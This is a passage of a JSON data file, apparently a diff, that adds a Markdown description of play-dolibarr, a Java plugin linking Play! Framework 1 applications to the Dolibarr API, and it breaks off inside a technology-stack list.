+      "descriptionMd": "# Introduction\nplay-dolibarr is a Java plugin for Play! Framework 1 that adds support for the Dolibarr API. It lets developers call Dolibarr services directly from their Play applications, simplifying integration of accounting, banking and other business functions. The plugin is designed for Play! developers who need to consume Dolibarr endpoints without writing custom HTTP clients.\n\n# Key Features\n- **Easy dependency management** – add `dolibarr -> dolibarr 1.8.3` to your `dependencies.yml` and point the repository URL to the Sismics Nexus archive.\n- **Configurable API access** – set `dolibarr.api.url`, `dolibarr.dolapikey`, and `dolibarr.mock` in `application.conf`. The plugin reads these values at runtime.\n- **Mock mode for development** – enable `dolibarr.mock=true` to simulate Dolibarr responses, allowing local testing without a live server.\n- **Typed service clients** – use the generated `DolibarrClient.get().getBankAccountService()` API to retrieve bank accounts and other resources with Java generics.\n- **Apache 2.0 licensed** – the source code is released under the Apache License 2.0, permitting commercial and open-source use.\n\n# Ecosystem and Community\nThe plugin ships with comprehensive documentation in its README, including step-by-step instructions for adding dependencies, configuring the application, and calling API services. It also provides a clear license badge and release status badge on GitHub. The project is maintained by Sismics and distributed through their Nexus repository, ensuring that developers can pull the plugin from a reliable artifact source.",
       "stack": [
         "Java",
         "Play",
